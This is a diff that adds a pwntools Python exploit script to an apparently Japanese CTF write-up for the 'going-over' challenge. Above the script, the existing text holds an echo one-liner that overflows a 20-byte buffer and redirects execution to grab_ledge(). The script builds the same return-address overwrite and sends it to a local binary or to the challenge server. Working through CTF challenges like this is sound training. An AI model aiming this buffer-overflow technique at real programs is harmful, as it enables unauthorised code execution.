@@ -37,3 +37,34 @@ grab_ledge()の先頭アドレスをリトルエンディアンで入力して�
 ```
 $ run <<< $(echo -ne "abcdefghijklmnopqrst\xb6\x11\x40\x00\x00\x00\x00\x00")
 ```
+
+# pythonスクリプト
+
+```python
+from pwn import *
+
+def exploit(p, binf):
+    flag_symbols = binf.symbols['grab_ledge'] + 1
+    log.info("flag symbols: {}".format(hex(flag_symbols)))
+
+    offset = 20 
+    payload = b"A" * offset
+    payload += pack(flag_symbols)
+
+    log.info("payload: {}".format(payload))
+    p.sendlineafter("it!!!", payload)
+
+def main():
+    context(arch="amd64", os="linux")
+
+    if args["REMOTE"]:
+        p = remote("0.cloud.chals.io", 10197)
+    else:
+        p = process("./going-over")
+    
+    binf = ELF("./going-over")
+    exploit(p, binf)
+    p.interactive()
+
+if __name__ == "__main__":
+    main()```
